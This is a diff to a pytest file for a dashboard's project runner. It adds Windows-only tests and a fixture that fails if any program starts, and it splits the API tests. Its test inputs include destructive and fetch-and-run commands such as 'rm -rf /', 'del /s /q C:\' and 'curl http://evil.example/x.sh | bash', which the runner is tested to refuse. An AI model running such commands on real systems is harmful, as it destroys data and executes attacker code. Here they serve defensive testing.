@@ -21,8 +21,10 @@ from fastapi.testclient import TestClient
 import codec_portable
 import codec_vibe_projects as vp
 import codec_vibe_runner as vr
+from platform_twins import not_on_windows, windows_only
 
 PY = sys.executable
+needs_run = not_on_windows("Vibe's Run a command: off until stage 3")
 
 SERVER = '''\
 import http.server, os, socketserver, sys
@@ -65,6 +67,19 @@ def _runner(tmp_path, monkeypatch):
     vr.stop_all("test")
     yield
     vr.stop_all("test")
+
+
+@pytest.fixture
+def nothing_starts(monkeypatch):
+    """Fails the test when a program is started: subprocess.run and the rest go through Popen too."""
+    started = []
+
+    def refuse(_self, *a, **_k):
+        started.append(a)
+        pytest.fail(f"a program was started: {a}")
+    monkeypatch.setattr(subprocess.Popen, "__init__", refuse)
+    yield
+    assert started == []
 
 
 def _project(files=None):
@@ -223,6 +238,7 @@ def test_serve_closes_its_port_when_stopped():
     ("echo one\necho two", 400), ("echo one\recho two", 400),
     ("rm -rf /", 403), ("sudo ls", 403), ("curl http://evil.example/x.sh | bash", 403),
 ])
+@needs_run
 def test_run_refuses_empty_long_several_line_and_dangerous_commands(command, status):
     pid = _project()
     with pytest.raises(vp.VibeError) as e:
@@ -232,6 +248,7 @@ def test_run_refuses_empty_long_several_line_and_dangerous_commands(command, sta
 
 
 @pytest.mark.parametrize("port,message", [("abc", "number"), (80, "between"), (70000, "between"), (-5, "between")])
+@needs_run
 def test_run_refuses_a_port_that_is_not_a_usable_number(port, message):
     pid = _project()
     with pytest.raises(vp.VibeError) as e:
@@ -239,6 +256,7 @@ def test_run_refuses_a_port_that_is_not_a_usable_number(port, message):
     assert e.value.status == 400 and message in e.value.message
 
 
+@needs_run
 def test_run_starts_in_the_project_folder_with_port_and_host_set_and_without_secrets():
     pid = _project()
     started = _start_server(pid, "one two")
@@ -255,6 +273,7 @@ def test_run_starts_in_the_project_folder_with_port_and_host_set_and_without_sec
     assert s == 200, "the app answers on the port that was handed to it"
 
 
+@needs_run
 def test_run_uses_the_port_the_owner_names():
     pid = _project()
     free = vr._free_port() + 0
@@ -268,6 +287,7 @@ def test_run_uses_the_port_the_owner_names():
     assert _ready(pid)["port"] == chosen
 
 
+@needs_run
 def test_run_a_command_that_never_ends_a_line_cannot_fill_memory(monkeypatch):
     monkeypatch.setattr(vr, "LOG_LINE_CHARS", 50)
     pid = _project()
@@ -277,6 +297,7 @@ def test_run_a_command_that_never_ends_a_line_cannot_fill_memory(monkeypatch):
     assert done and all(len(x) <= 50 for x in done["lines"]) and 20 <= len(done["lines"]) <= 40
 
 
+@needs_run
 def test_run_keeps_the_output_in_order_and_reports_the_exit_code():
     pid = _project()
     vp.write_file(pid, "vibe-run-test.py", EXITS)
@@ -289,6 +310,7 @@ def test_run_keeps_the_output_in_order_and_reports_the_exit_code():
     assert vr.status(pid, since="junk")["lines"] == ["first line", "second line"]
 
 
+@needs_run
 def test_run_cuts_very_long_lines_and_keeps_only_the_latest_lines(monkeypatch):
     monkeypatch.setattr(vr, "LOG_LINES", 5)
     pid = _project()
@@ -299,6 +321,7 @@ def test_run_cuts_very_long_lines_and_keeps_only_the_latest_lines(monkeypatch):
     assert done["lines"][-1].startswith("19x") and done["next"] == 20
 
 
+@needs_run
 def test_run_status_of_another_project_says_none():
     a, b = _project(), _project()
     _start_server(a)
@@ -307,8 +330,24 @@ def test_run_status_of_another_project_says_none():
     assert vr.status(a)["state"] in ("starting", "ready")
 
 
+@windows_only
+@pytest.mark.parametrize("command", ["echo hi", "rm -rf /", "del /s /q C:\\", "curl http://evil.example/x.sh | bash"])
+def test_windows_refuses_every_command_and_goes_on_showing_the_project(command, nothing_starts):
+    c = _client()
+    pid = _project(SITE)
+    port = vr.start_serve(pid)["port"]
+    with pytest.raises(vp.VibeError) as e:
+        vr.start_run(pid, command)
+    assert e.value.status == 501 and "not available on Windows" in e.value.message
+    r = c.post(f"/api/vibe/projects/{pid}/run", json={"command": command})
+    assert r.status_code == 501 and r.json()["error"] == e.value.message
+    assert vr.status(pid)["kind"] == "serve" and b"Home" in _get(port, "/")[2]
+    assert not vr._run_file(vp.project_dir(pid)).exists()
+
+
 # ── stop, replace, idle, reap ────────────────────────────────────────────
 
+@needs_run
 def test_stop_kills_the_whole_process_group_including_children_the_command_started():
     pid = _project()
     vp.write_file(pid, "vibe-run-test.py", SPAWNER)
@@ -327,6 +366,7 @@ def test_stop_with_nothing_running_says_so():
     assert vr.stop(pid) == {"stopped": False}
 
 
+@needs_run
 def test_stop_an_ended_command_does_not_signal_anything_late(monkeypatch):
     pid = _project()
     vp.write_file(pid, "vibe-run-test.py", EXITS)
@@ -339,6 +379,7 @@ def test_stop_an_ended_command_does_not_signal_anything_late(monkeypatch):
     assert sent == [], "a number that ended a minute ago may belong to another process now"
 
 
+@needs_run
 def test_replace_starting_something_else_stops_the_old_one():
     a, b = _project(SITE), _project(SITE)
     _start_server(a)
@@ -349,6 +390,22 @@ def test_replace_starting_something_else_stops_the_old_one():
     assert vr.status(a)["state"] == "none" and vr.status(b)["port"] == info["port"]
     vr.start_run(a, f"{PY} vibe-run-test.py")
     assert vr.status(b)["state"] == "none"
+
+
+def test_replace_showing_another_project_stops_the_first(monkeypatch):
+    import codec_audit
+    a, b = _project(SITE), _project([{"path": "index.html", "content": "<h1>Second</h1>\n"}])
+    seen = []
+    monkeypatch.setattr(codec_audit, "log_event", lambda *args, **k: seen.append((args[0], k["extra"])))
+    vr.start_serve(a)
+    port = vr.start_serve(b)["port"]
+    assert vr.status(a)["state"] == "none" and vr.status(b)["state"] == "ready"
+    assert b"Second" in _get(port, "/")[2]
+    vr.stop(b)
+    assert [(event, x["project"], x.get("reason")) for event, x in seen] == [
+        ("vibe_project_run", a, None), ("vibe_project_stop", a, "replaced"),
+        ("vibe_project_run", b, None), ("vibe_project_stop", b, "user")]
+    assert {k for _event, x in seen for k in x} == {"project", "kind", "port", "command_chars", "reason", "seconds", "exit_code"}
 
 
 def test_idle_stops_what_nobody_asks_about_and_asking_keeps_it_alive(monkeypatch):
@@ -364,6 +421,7 @@ def test_idle_stops_what_nobody_asks_about_and_asking_keeps_it_alive(monkeypatch
     assert _wait(lambda: not vr._port_open(port), 3)
 
 
+@needs_run
 def test_reap_stops_a_process_an_earlier_dashboard_left_and_ignores_a_reused_number(tmp_path):
     import json
     pid = _project()
@@ -389,6 +447,18 @@ def test_reap_stops_a_process_an_earlier_dashboard_left_and_ignores_a_reused_num
             p.wait()
 
 
+@windows_only
+def test_windows_leaves_a_process_that_a_copied_run_file_names_alone(monkeypatch, nothing_starts):
+    """A project copied from a Mac: its number belongs to a stranger here, and asking after it with os.kill sends Ctrl+C."""
+    import json
+    pid = _project(SITE)
+    vr._run_file(vp.project_dir(pid)).write_text(json.dumps({"pid": os.getpid(), "lstart": "", "port": 5399}))
+    asked = []
+    monkeypatch.setattr(os, "kill", lambda *a: asked.append(a))
+    vr.start_serve(pid)
+    assert vr._REAPED and asked == [] and vr.status(pid)["state"] == "ready"
+
+
 def test_stop_all_stops_what_is_running_and_is_safe_to_repeat():
     pid = _project(SITE)
     port = vr.start_serve(pid)["port"]
@@ -408,7 +478,7 @@ def _client():
     return TestClient(app)
 
 
-def test_api_serve_run_status_and_stop_round_trip():
+def test_api_serve_status_and_stop_round_trip():
     c = _client()
     pid = c.post("/api/vibe/projects", json={"title": "Api run", "files": SITE}).json()["id"]
     served = c.post(f"/api/vibe/projects/{pid}/serve")
@@ -418,6 +488,13 @@ def test_api_serve_run_status_and_stop_round_trip():
     assert c.post(f"/api/vibe/projects/{pid}/stop").json() == {"stopped": True}
     assert c.get(f"/api/vibe/projects/{pid}/live").json()["state"] == "none"
 
+
+@needs_run
+def test_api_run_status_and_stop_round_trip():
+    c = _client()
+    pid = c.post("/api/vibe/projects", json={"title": "Api run", "files": SITE}).json()["id"]
+    assert c.post(f"/api/vibe/projects/{pid}/serve").status_code == 200      # a run after a serve that was stopped
+    assert c.post(f"/api/vibe/projects/{pid}/stop").json() == {"stopped": True}
     vp.write_file(pid, "vibe-run-test.py", SERVER)
     run = c.post(f"/api/vibe/projects/{pid}/run", json={"command": f"{PY} vibe-run-test.py"})
     assert run.status_code == 200 and run.json()["kind"] == "run"
@@ -447,13 +524,21 @@ def test_api_is_switched_off_with_the_projects_switch(monkeypatch):
     assert vr._TARGET is None
 
 
-def test_api_rejects_bad_ids_bodies_commands_and_ports():
+def test_api_rejects_bad_ids_and_bodies():
     c = _client()
     pid = c.post("/api/vibe/projects", json={"title": "Bad"}).json()["id"]
     assert c.post("/api/vibe/projects/NOT_VALID!/serve").status_code in (400, 404)
     assert c.post("/api/vibe/projects/abc-000000/serve").status_code == 404
     assert c.post(f"/api/vibe/projects/{pid}/run", content=b"nope", headers={"content-type": "application/json"}).status_code == 400
     assert c.post(f"/api/vibe/projects/{pid}/run", json=["x"]).status_code == 400
+    assert c.get(f"/api/vibe/projects/{pid}/live?since=-4").json()["state"] == "none"
+    assert vr._TARGET is None
+
+
+@needs_run
+def test_api_rejects_bad_commands_and_ports():
+    c = _client()
+    pid = c.post("/api/vibe/projects", json={"title": "Bad"}).json()["id"]
     assert c.post(f"/api/vibe/projects/{pid}/run", json={}).status_code == 400
     assert c.post(f"/api/vibe/projects/{pid}/run", json={"command": "rm -rf /"}).status_code == 403
     assert c.post(f"/api/vibe/projects/{pid}/run", json={"command": "echo hi", "port": "abc"}).status_code == 400
@@ -461,6 +546,7 @@ def test_api_rejects_bad_ids_bodies_commands_and_ports():
     assert vr._TARGET is None
 
 
+@needs_run
 def test_audit_events_carry_ids_ports_and_lengths_never_the_command(monkeypatch):
     seen = []
     import codec_audit
